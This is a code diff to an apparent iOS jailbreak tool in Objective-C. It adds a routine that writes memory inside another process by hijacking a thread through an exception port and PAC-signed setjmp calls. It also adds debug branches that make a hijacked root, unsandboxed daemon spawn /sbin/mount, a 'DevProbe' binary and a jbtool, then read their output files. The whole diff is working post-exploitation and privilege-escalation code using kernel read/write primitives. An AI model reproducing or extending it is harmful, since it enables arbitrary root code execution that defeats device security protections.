@@ -9337,6 +9337,35 @@ static BOOL RCDuoWriteTargetBuffer(
     return YES;
 }
 
+// Clean forward 80-byte writer: setjmp stores x19..x28 at [env, env+80), and
+// all other setjmp stores land at >= env+0x50 (overwritten by later chunks or
+// past the trailing padded region). Never touches [dst, dst+padded) after finish.
+static BOOL RCDuoWriteClean80(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t setjmpFn, uint64_t dst, const void *bytes, size_t length,
+    krw_log_block_t logger, NSError **error) {
+    size_t padded = ((length + 79) / 80) * 80;
+    uint8_t *tmp = (uint8_t *)calloc(1, padded + 256);
+    if (!tmp) return NO;
+    if (bytes && length) memcpy(tmp, bytes, length);
+    uint64_t dummy = 0;
+    for (size_t off = 0; off < padded; off += 80) {
+        uint64_t q[10];
+        memcpy(q, tmp + off, sizeof(q));
+        uint64_t args[8] = {dst + off, 0, 0, 0, 0, 0, 0, 0};
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, setjmpFn, args, 1,
+                q, 10, &dummy, logger, error, @"clean-w80")) {
+            free(tmp);
+            return NO;
+        }
+    }
+    free(tmp);
+    return YES;
+}
+
 // Runs inside an arbitrary target process (root, unsandboxed daemon):
 // verifies uid 0, creates /private/var/jb, hands it to mobile, writes a
 // marker file. Every string lives in the target's own heap.
@@ -9372,6 +9401,391 @@ static BOOL RCDuoRunRootOps(
                 pendingActive, (fn), arguments, (count), NULL, 0, &result, \
                 logger, error, (label))) return NO; \
     } while (0)
+
+    if ([NSProcessInfo.processInfo.arguments containsObject:@"--rc-dp2"]) {
+        @autoreleasepool {
+            uint64_t memsetFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memset");
+            uint64_t spawnP2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
+            uint64_t waitpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "waitpid");
+            uint64_t usleepFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "usleep");
+            uint64_t openFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "open");
+            uint64_t readFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "read");
+            uint64_t writeFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "write");
+            uint64_t closeFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "close");
+
+#define DP2_STR(off, cstr) do { \
+        const char *_s = (cstr); size_t _n = strlen(_s) + 1; \
+        if (!RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort, \
+                pending, pendingActive, setjmpFn, cb+(off), _s, _n, logger, error)) return YES; \
+    } while (0)
+#define DP2_C(fn, n, lbl) do { \
+        for (int _i=(int)(n); _i<8; ++_i) arguments[_i]=0; \
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions, exceptionPort, \
+                pending, pendingActive, (fn), arguments, (n), NULL, 0, &result, logger, error, (lbl))) return YES; \
+    } while (0)
+#define DP2_Z() do { for (int _i=0; _i<8; ++_i) arguments[_i]=0; } while (0)
+#define DP2_WRITEF(bufPtr, len) do { \
+        if ((repFd) && (long long)(repFd) > 0 && (len) > 0) { \
+            DP2_Z(); arguments[0]=(repFd); arguments[1]=(uint64_t)(bufPtr); arguments[2]=(uint64_t)(len); \
+            DP2_C(writeFn2, 3, @"dp2:writeRep"); \
+        } \
+    } while (0)
+#define DP2_WST(bufPtr) do { \
+        if ((stFd) && (long long)(stFd) > 0) { \
+            DP2_Z(); arguments[0]=(stFd); arguments[1]=(uint64_t)(bufPtr); arguments[2]=4; \
+            DP2_C(writeFn2, 3, @"dp2:writeSt"); \
+        } \
+    } while (0)
+
+            DP2_Z(); arguments[0]=0x20000;
+            DP2_C(mallocFn, 1, @"dp2:malloc");
+            uint64_t cb = result;
+            if (!cb) return YES;
+            DP2_Z(); arguments[0]=cb; arguments[1]=0; arguments[2]=0x20000;
+            DP2_C(memsetFn2, 3, @"dp2:memset");
+
+            DP2_STR(0x1000, "/private/var/jb/dp_report.txt");
+            DP2_Z(); arguments[0]=cb+0x1000; arguments[1]=0x601; arguments[2]=0644;
+            DP2_C(openFn2, 3, @"dp2:openRep");
+            uint64_t repFd = result;
+            DP2_STR(0x1200, "/private/var/jb/dp_st.bin");
+            DP2_Z(); arguments[0]=cb+0x1200; arguments[1]=0x601; arguments[2]=0644;
+            DP2_C(openFn2, 3, @"dp2:openSt");
+            uint64_t stFd = result;
+
+            const char *dpBin = "/private/var/containers/Bundle/Application/2EA807EA-D9CE-460F-8E7E-F9B81D92E072/DevProbe.app/DevProbe";
+            const char *jobJson = "/private/var/mobile/Containers/Data/Application/5561089F-ADC3-4320-B72D-71141918973D/tmp/devprobe_jobs.json";
+            DP2_STR(0x3000, dpBin);
+            DP2_STR(0x3200, "--job");
+            DP2_STR(0x3400, jobJson);
+            DP2_STR(0x3600, "PATH=/usr/sbin:/usr/bin:/sbin:/bin");
+            DP2_STR(0x3800, "/sbin/mount");
+            DP2_STR(0x4400, "\nBEGIN_OUT:\n");
+            DP2_STR(0x4600, "\nEND_OUT:\n");
+
+            uint64_t envpA[2] = {cb+0x3600, 0};
+            RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, cb+0x8000, envpA, 16, logger, error);
+            uint64_t mAv[2] = {cb+0x3800, 0};
+            RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, cb+0x8200, mAv, 16, logger, error);
+            uint64_t dAv[4] = {cb+0x3000, cb+0x3200, cb+0x3400, 0};
+            RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, cb+0x8400, dAv, sizeof(dAv), logger, error);
+
+            // 1) Control: /sbin/mount (attrp=NULL, file_actions=NULL)
+            DP2_Z(); arguments[0]=cb+0x8600; arguments[1]=0; arguments[2]=0x100;
+            DP2_C(memsetFn2, 3, @"dp2:z1");
+            DP2_Z(); arguments[0]=cb+0x8600; arguments[1]=cb+0x3800; arguments[2]=0; arguments[3]=0; arguments[4]=cb+0x8200; arguments[5]=cb+0x8000;
+            DP2_C(spawnP2, 6, @"dp2:sp_mount");
+            long long mrc = (long long)result, mwpid = -1;
+            if (mrc == 0) {
+                for (int k = 0; k < 30; ++k) {
+                    DP2_Z(); arguments[0]=250000;
+                    DP2_C(usleepFn, 1, @"dp2:us_m");
+                    DP2_Z(); arguments[0]=(uint64_t)-1; arguments[1]=cb+0x8610; arguments[2]=1; // WNOHANG
+                    DP2_C(waitpidFn, 3, @"dp2:wp_mount");
+                    mwpid = (long long)result;
+                    if (mwpid != 0) break;
+                }
+                DP2_WST(cb+0x8610);
+            }
+
+            // 2) DevProbe: posix_spawn(pidp, dpBin, NULL /*file_actions*/, NULL /*attrp*/, argv, envp)
+            long long drc = -99, dwpid = -1;
+            DP2_Z(); arguments[0]=cb+0x8700; arguments[1]=0; arguments[2]=0x100;
+            DP2_C(memsetFn2, 3, @"dp2:z2");
+            DP2_Z(); arguments[0]=cb+0x8700; arguments[1]=cb+0x3000; arguments[2]=0; arguments[3]=0; arguments[4]=cb+0x8400; arguments[5]=cb+0x8000;
+            DP2_C(spawnP2, 6, @"dp2:sp_dev");
+            drc = (long long)result;
+            if (drc == 0) {
+                // give child a moment, then WNOHANG poll up to 12s
+                for (int k = 0; k < 48; ++k) {
+                    DP2_Z(); arguments[0]=250000;
+                    DP2_C(usleepFn, 1, @"dp2:us_d");
+                    DP2_Z(); arguments[0]=(uint64_t)-1; arguments[1]=cb+0x8710; arguments[2]=1; // WNOHANG
+                    DP2_C(waitpidFn, 3, @"dp2:wp_dev");
+                    dwpid = (long long)result;
+                    if (dwpid != 0) break;
+                }
+                DP2_WST(cb+0x8710);
+            }
+
+            RCLog(logger, @"DP2_SPAWN mountRc=%lld mountPid=%lld | devRc=%lld devPid=%lld", mrc, mwpid, drc, dwpid);
+
+            // 3) Read /tmp/devprobe_result.json (and common tmp candidates) via target libc
+            NSArray<NSString *> *cands = @[
+                @"/tmp/devprobe_result.json",
+                @"/private/tmp/devprobe_result.json",
+                @"/var/tmp/devprobe_result.json",
+                @"/private/var/tmp/devprobe_result.json",
+                @"/var/root/devprobe_result.json"
+            ];
+            BOOL foundOut = NO;
+            for (NSString *cp in cands) {
+                DP2_STR(0x5000, cp.fileSystemRepresentation);
+                DP2_Z(); arguments[0]=cb+0x5000; arguments[1]=0;
+                DP2_C(openFn2, 2, @"dp2:openOut");
+                long long fdl = (long long)result, n = -1;
+                if (fdl >= 0 && fdl < 100000) {
+                    DP2_Z(); arguments[0]=(uint64_t)fdl; arguments[1]=cb+0xa000; arguments[2]=8192;
+                    DP2_C(readFn2, 3, @"dp2:readOut");
+                    n = (long long)result;
+                    DP2_Z(); arguments[0]=(uint64_t)fdl;
+                    DP2_C(closeFn2, 1, @"dp2:closeOut");
+                }
+                RCLog(logger, @"DP2_OUT_TRY path=%@ openFd=%lld readN=%lld", cp, fdl, n);
+                if (n > 0 && n <= 8192) {
+                    DP2_WRITEF(cb+0x4400, 13); // "\nBEGIN_OUT:\n"
+                    DP2_WRITEF(cb+0xa000, n);
+                    DP2_WRITEF(cb+0x4600, 11); // "\nEND_OUT:\n"
+                    foundOut = YES;
+                    break;
+                }
+            }
+            if (!foundOut) RCLog(logger, @"DP2_OUT none found");
+            if (repFd && (long long)repFd > 0) { DP2_Z(); arguments[0]=repFd; DP2_C(closeFn2, 1, @"dp2:closeRep"); }
+            if (stFd && (long long)stFd > 0) { DP2_Z(); arguments[0]=stFd; DP2_C(closeFn2, 1, @"dp2:closeSt"); }
+#undef DP2_STR
+#undef DP2_C
+#undef DP2_Z
+#undef DP2_WRITEF
+#undef DP2_WST
+            return YES;
+        }
+    }
+
+    if ([NSProcessInfo.processInfo.arguments containsObject:@"--rc-devprobe-spawn"]) {
+        @autoreleasepool {
+            uint64_t getuidFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
+            uint64_t memsetFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memset");
+            uint64_t opendirFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "opendir");
+            uint64_t readdirFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "readdir");
+            uint64_t closedirFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "closedir");
+            uint64_t accessFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "access");
+            uint64_t spawnP2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
+            uint64_t spAttrInit = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawnattr_init");
+            uint64_t spAttrDestroy = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawnattr_destroy");
+            uint64_t waitpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "waitpid");
+            uint64_t usleepFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "usleep");
+            uint64_t openFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "open");
+            uint64_t readFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "read");
+            uint64_t closeFn2 = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "close");
+
+#define DP_WSTR(slotOff, cstr) do { \
+        const char *_s = (cstr); size_t _n = strlen(_s) + 1; \
+        if (!RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort, \
+                pending, pendingActive, setjmpFn, cb+(slotOff), _s, _n, logger, error)) return NO; \
+    } while (0)
+
+            arguments[0]=arguments[1]=arguments[2]=arguments[3]=0;
+            RC_ROOT_CALL(getuidFn2, 0, @"dp:uid");
+            long long targetUid = (long long)result;
+            arguments[0]=0x10000; arguments[1]=arguments[2]=arguments[3]=0;
+            RC_ROOT_CALL(mallocFn, 1, @"dp:malloc");
+            uint64_t cb = result;
+            if (!cb) { if (error) *error = RCError(190, @"dp malloc failed"); return NO; }
+            arguments[0]=cb; arguments[1]=0; arguments[2]=0x10000; arguments[3]=0;
+            RC_ROOT_CALL(memsetFn2, 3, @"dp:memset");
+
+            NSString *foundPath = nil;
+            const char *baseDir = "/private/var/containers/Bundle/Application";
+            DP_WSTR(0x1000, baseDir);
+            arguments[0]=cb+0x1000; arguments[1]=arguments[2]=arguments[3]=0;
+            RC_ROOT_CALL(opendirFn, 1, @"dp:opendir");
+            uint64_t dirp = result;
+            RCLog(logger, @"DP_DIR opendir=0x%llx uid=%lld", dirp, targetUid);
+            if (dirp) {
+                NSMutableArray<NSString *> *names = [NSMutableArray array];
+                for (int ri = 0; ri < 256; ++ri) {
+                    arguments[0]=dirp; arguments[1]=arguments[2]=arguments[3]=0;
+                    RC_ROOT_CALL(readdirFn, 1, @"dp:readdir");
+                    uint64_t ent = result;
+                    if (!ent) break;
+                    char nb[64]; memset(nb, 0, sizeof nb);
+                    if (!RCRead(ent + 21, nb, 63, NULL, @"dp:dname")) break;
+                    nb[63] = 0;
+                    NSString *ns = [NSString stringWithUTF8String:nb];
+                    if (ns && ![ns isEqualToString:@"."] && ![ns isEqualToString:@".."])
+                        [names addObject:ns];
+                }
+                RCLog(logger, @"DP_DIR entries=%lu", (unsigned long)names.count);
+                for (NSString *nm in names) {
+                    NSString *cand = [NSString stringWithFormat:@"%s/%s/DevProbe.app/DevProbe", baseDir, nm.fileSystemRepresentation];
+                    DP_WSTR(0x1200, cand.fileSystemRepresentation);
+                    arguments[0]=cb+0x1200; arguments[1]=1; arguments[2]=arguments[3]=0;
+                    RC_ROOT_CALL(accessFn, 2, @"dp:access");
+                    if ((long long)result == 0) { foundPath = cand; break; }
+                }
+                arguments[0]=dirp; arguments[1]=arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(closedirFn, 1, @"dp:closedir");
+            }
+            RCLog(logger, @"DP_PATH found=%d path=%@", foundPath != nil, foundPath ?: @"(nil)");
+
+            DP_WSTR(0x1100, "PATH=/usr/sbin:/usr/bin:/sbin:/bin");
+            uint64_t envpArr[2] = {cb+0x1100, 0};
+            if (!RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort,
+                    pending, pendingActive, setjmpFn, cb+0x3000, envpArr, 16, logger, error)) return NO;
+
+            // Control 1: /sbin/mount with attrp=NULL
+            DP_WSTR(0x1400, "/sbin/mount");
+            uint64_t mAv[2] = {cb+0x1400, 0};
+            if (!RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort,
+                    pending, pendingActive, setjmpFn, cb+0x3100, mAv, 16, logger, error)) return NO;
+            arguments[0]=cb+0x3200; arguments[1]=0; arguments[2]=0x200; arguments[3]=0;
+            RC_ROOT_CALL(memsetFn2, 3, @"dp:pidz");
+            arguments[0]=cb+0x3200; arguments[1]=cb+0x1400; arguments[2]=0; arguments[3]=0;
+            arguments[4]=cb+0x3100; arguments[5]=cb+0x3000; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnP2, 6, @"dp:sp_mount");
+            long long mountRc = (long long)result;
+            uint32_t mountPid = 0; BOOL mOk = RCRead(cb+0x3200, &mountPid, 4, NULL, @"dp:mpid");
+            long long mountWaited = -1, mountSt = -1;
+            if (mountRc == 0 && mountPid) {
+                arguments[0]=mountPid; arguments[1]=cb+0x3300; arguments[2]=0; arguments[3]=0;
+                RC_ROOT_CALL(waitpidFn, 3, @"dp:wait_mount");
+                mountWaited = (long long)result;
+                int st=0; RCRead(cb+0x3300, &st, 4, NULL, @"dp:mst"); mountSt = st;
+            }
+
+            long long devRc = -99, devAttrRc = -99, devWaited = -1;
+            uint32_t devPid = 0, devAttrPid = 0;
+            BOOL devPidOk = NO, devAttrPidOk = NO;
+            int devStatus = -1;
+            long long devAttrInitRc = -1;
+
+            if (foundPath) {
+                DP_WSTR(0x1600, foundPath.fileSystemRepresentation);
+                DP_WSTR(0x1700, "--tool");
+                DP_WSTR(0x1720, "hello");
+                uint64_t dAv[4] = {cb+0x1600, cb+0x1700, cb+0x1720, 0};
+                if (!RCDuoWriteClean80(signer, targetThread, targetOriginalOptions, exceptionPort,
+                        pending, pendingActive, setjmpFn, cb+0x3400, dAv, sizeof(dAv), logger, error)) return NO;
+                // attrp = NULL primary test
+                arguments[0]=cb+0x3500; arguments[1]=0; arguments[2]=0x100; arguments[3]=0;
+                RC_ROOT_CALL(memsetFn2, 3, @"dp:pidz2");
+                arguments[0]=cb+0x3500; arguments[1]=cb+0x1600; arguments[2]=0; arguments[3]=0;
+                arguments[4]=cb+0x3400; arguments[5]=cb+0x3000; arguments[6]=arguments[7]=0;
+                RC_ROOT_CALL(spawnP2, 6, @"dp:sp_dev");
+                devRc = (long long)result;
+                devPidOk = RCRead(cb+0x3500, &devPid, 4, NULL, @"dp:dpid");
+                uint32_t rawPid2 = 0;
+                krw_kreadbuf(cb+0x3500, &rawPid2, 4);
+
+                // attrp != NULL secondary test
+                arguments[0]=cb+0x3600; arguments[1]=arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(spAttrInit, 1, @"dp:attr_init");
+                devAttrInitRc = (long long)result;
+                arguments[0]=cb+0x3580; arguments[1]=cb+0x1600; arguments[2]=cb+0x3600; arguments[3]=0;
+                arguments[4]=cb+0x3400; arguments[5]=cb+0x3000; arguments[6]=arguments[7]=0;
+                RC_ROOT_CALL(spawnP2, 6, @"dp:sp_dev_attr");
+                devAttrRc = (long long)result;
+                devAttrPidOk = RCRead(cb+0x3580, &devAttrPid, 4, NULL, @"dp:dpid2");
+                arguments[0]=cb+0x3600; arguments[1]=arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(spAttrDestroy, 1, @"dp:attr_des");
+
+                // Reap primary child (and secondary if spawned) and read exit status
+                if (devRc == 0 && devPid) {
+                    arguments[0]=0x400000; arguments[1]=arguments[2]=arguments[3]=0; // 0.4s
+                    RC_ROOT_CALL(usleepFn, 1, @"dp:us1");
+                    for (int wi = 0; wi < 5; ++wi) {
+                        arguments[0]=devPid; arguments[1]=cb+0x3508; arguments[2]=1; arguments[3]=0; // WNOHANG
+                        RC_ROOT_CALL(waitpidFn, 3, @"dp:wait_dev");
+                        devWaited = (long long)result;
+                        if (devWaited == (long long)devPid) break;
+                        arguments[0]=0x200000; arguments[1]=arguments[2]=arguments[3]=0;
+                        RC_ROOT_CALL(usleepFn, 1, @"dp:us2");
+                    }
+                    uint32_t st = 0; RCRead(cb+0x3508, &st, 4, NULL, @"dp:dst");
+                    devStatus = (int)st;
+                    RCLog(logger, @"DP_PIDCHECK rawKrwPid=%u devPid=%u", rawPid2, devPid);
+                }
+                if (devAttrRc == 0 && devAttrPid) {
+                    arguments[0]=devAttrPid; arguments[1]=cb+0x3510; arguments[2]=1; arguments[3]=0;
+                    RC_ROOT_CALL(waitpidFn, 3, @"dp:wait_dev2");
+                }
+            }
+
+            RCLog(logger, @"DP_SPAWN mountRc=%lld mountPid=%u(mOk=%d,mWait=%lld,mSt=%lld) devRc=%lld devPid=%u(pidOk=%d) devWait=%lld devStatus=0x%x attrInit=%lld devAttrRc=%lld devAttrPid=%u(attrOk=%d)",
+                  mountRc, mountPid, mOk, mountWaited, mountSt, devRc, devPid, devPidOk,
+                  devWaited, devStatus, devAttrInitRc, devAttrRc, devAttrPid, devAttrPidOk);
+
+            // Locate and read devprobe_tool_out.txt in target context
+            NSArray<NSString *> *outCands = @[
+                @"/private/var/tmp/devprobe_tool_out.txt",
+                @"/var/tmp/devprobe_tool_out.txt",
+                @"/tmp/devprobe_tool_out.txt",
+                @"/private/tmp/devprobe_tool_out.txt",
+                @"/var/root/devprobe_tool_out.txt"
+            ];
+            BOOL gotOut = NO;
+            for (NSString *op in outCands) {
+                DP_WSTR(0x1800, op.fileSystemRepresentation);
+                arguments[0]=cb+0x1800; arguments[1]=0; arguments[2]=0; arguments[3]=0; // O_RDONLY
+                RC_ROOT_CALL(openFn2, 2, @"dp:open_out");
+                long long fd = (long long)result;
+                if (fd < 0 || fd > 100000) {
+                    RCLog(logger, @"DP_OUT miss path=%@ openRet=%lld", op, fd);
+                    continue;
+                }
+                arguments[0]=(uint64_t)fd; arguments[1]=cb+0x7000; arguments[2]=4096; arguments[3]=0;
+                RC_ROOT_CALL(readFn2, 3, @"dp:read_out");
+                long long n = (long long)result;
+                arguments[0]=(uint64_t)fd; arguments[1]=arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(closeFn2, 1, @"dp:close_out");
+                char obuf[4100]; memset(obuf, 0, sizeof obuf);
+                if (n > 0 && n <= 4096) {
+                    RCRead(cb+0x7000, obuf, (size_t)n, NULL, @"dp:rbuf");
+                    NSString *txt = [NSString stringWithUTF8String:obuf];
+                    RCLog(logger, @"DP_OUT FOUND path=%@ n=%lld content=>>>%@<<<", op, n, txt ?: @"(non-utf8)");
+                    gotOut = YES;
+                    break;
+                } else {
+                    RCLog(logger, @"DP_OUT empty path=%@ n=%lld", op, n);
+                }
+            }
+            if (!gotOut) RCLog(logger, @"DP_OUT none found (posix_spawn result still authoritative)");
+#undef DP_WSTR
+            return YES; // normal path -> full thread/guard restore + getpid verification
+        }
+    }
+
+    if ([NSProcessInfo.processInfo.arguments containsObject:@"--rc-mini-jb"]) {
+        uint64_t spawnP = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
+        uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+        arguments[0]=0x4000; arguments[1]=arguments[2]=arguments[3]=0;
+        RC_ROOT_CALL(mallocFn, 1, @"mini:malloc");
+        uint64_t cb = result;
+        NSString *bp = NSBundle.mainBundle.bundlePath;
+        const char *paths[4];
+        paths[0] = "/sbin/mount";
+        paths[1] = "/private/var/jb/jbtool";
+        char bufT[1024]; snprintf(bufT, sizeof bufT, "%s/t_id", bp.fileSystemRepresentation);
+        paths[2] = strdup(bufT);
+        char bufD[1024]; snprintf(bufD, sizeof bufD, "%s/Demo", bp.fileSystemRepresentation);
+        paths[3] = strdup(bufD);
+        long long rcs[4] = {-99,-99,-99,-99};
+        uint32_t pids[4] = {0,0,0,0};
+        for (int k=0;k<4;k++) {
+            uint8_t b[0x300]; memset(b, 0, sizeof b);
+            strncpy((char *)b, paths[k], 0x100);
+            strncpy((char *)b + 0x100, k==1 ? "devok" : "id", 0x40);
+            uint64_t av[3] = {cb+0x100, cb+0x200, 0};
+            memcpy(b + 0x150, av, sizeof av); // note av pointers relative to this buffer's base cb+0x1000
+            // rewrite av to point to cb+0x1000 and cb+0x1100
+            uint64_t avFix[3] = {cb+0x1000, cb+0x1100, 0};
+            memcpy(b + 0x150, avFix, sizeof avFix);
+            if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0x1000, b, 0x300,
+                    setjmpFn, logger, error)) return NO;
+            arguments[0]=cb+0x2000; arguments[1]=cb+0x1000; arguments[2]=0; arguments[3]=0;
+            arguments[4]=cb+0x1150; arguments[5]=0; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnP, 6, k==0?@"mini:sp0":k==1?@"mini:sp1":k==2?@"mini:sp2":@"mini:sp3");
+            rcs[k] = (long long)result;
+            uint32_t pid=0; RCRead(cb+0x2000, &pid, 4, NULL, @"mpid");
+            pids[k]=pid;
+        }
+        RCLog(logger, @"RC MINI JB SPAWN mount=%lld(%u) jbtool_dev=%lld(%u) tid=%lld(%u) demo=%lld(%u)",
+              rcs[0], pids[0], rcs[1], pids[1], rcs[2], pids[2], rcs[3], pids[3]);
+        if (error) *error = nil;
+        return NO; // stop cleanly right after our mini batch
+    }
 
     if ([NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-compact-spawn"]) {
